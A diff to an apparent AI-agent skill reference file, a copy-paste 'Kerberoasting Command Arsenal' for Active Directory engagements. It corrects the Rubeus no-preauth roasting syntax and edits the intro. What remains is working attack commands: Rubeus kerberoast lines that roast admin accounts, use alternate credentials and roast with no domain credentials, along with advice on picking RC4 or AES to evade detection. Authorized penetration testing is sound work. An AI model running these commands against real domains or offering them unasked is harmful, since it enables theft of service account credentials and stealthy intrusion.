@@ -1,6 +1,6 @@
 # Kerberoasting Command Arsenal — `godmode-kerberoasting`
 
-Exhaustive, copy-paste command set for authorized AD engagements. `SKILL.md` carries the methodology and the curated subset; this file is the long tail. Pick by position (Windows domain context vs Linux/remote vs no-creds) and by OPSEC posture (RC4 fast-crack vs AES stealth). Replace `domain.local`, `DC_IP`, `user`, `pass`, `svc-sql` as needed.
+Full copy-paste command set for authorized AD engagements. `SKILL.md` carries the methodology and the curated subset; this file is the long tail. Pick by position (Windows domain context vs Linux/remote vs no-creds) and by OPSEC posture (RC4 fast-crack vs AES stealth). Replace `domain.local`, `DC_IP`, `user`, `pass`, `svc-sql` as needed.
 
 Legend: **RC4** = etype 23, fast crack, loud (downgrade signal); **AES** = etype 17/18, slow crack, quiet.
 
@@ -75,10 +75,11 @@ Rubeus.exe kerberoast /ldapfilter:'(admincount=1)' /format:hashcat
 Rubeus.exe kerberoast /creduser:domain.local\user2 /credpassword:Passw0rd /format:hashcat
 
 # NO-CRED roast: an SPN account that ALSO has DONT_REQ_PREAUTH (rare but full credential-less)
-Rubeus.exe kerberoast /nopreauth:svc-legacy /domain:domain.local /dc:DC_IP /format:hashcat
+Rubeus.exe kerberoast /nopreauth:nopreauth-user /spn:MSSQLSvc/sql01.domain.local:1433 /domain:domain.local /dc:DC_IP /format:hashcat
+# /nopreauth names the DONT_REQ_PREAUTH account (the requester); /spn (or /spns) names the target to roast and is REQUIRED with /nopreauth. The hash is the target SPN account's.
 ```
 
-`/stats` → recon with zero tickets. `/rc4opsec` → only roasts accounts already supporting RC4 (no downgrade signal). `/aes` → AES tickets, blends with normal traffic but slow to crack. `/nopreauth` → abuses the AS exchange to roast with no domain credentials when the SPN account also disables pre-auth.
+`/stats` → recon with zero tickets. `/rc4opsec` → only roasts accounts already supporting RC4 (no downgrade signal). `/aes` → AES tickets, blends with normal traffic but slow to crack. `/nopreauth:<user>` → use a pre-auth-disabled account to request a service ticket for a separate target SPN (requires `/spn`/`/spns`), roasting with no domain credentials (Charlie Clark). The requester need not have an SPN; the hash is the target's.
 
 ---
 
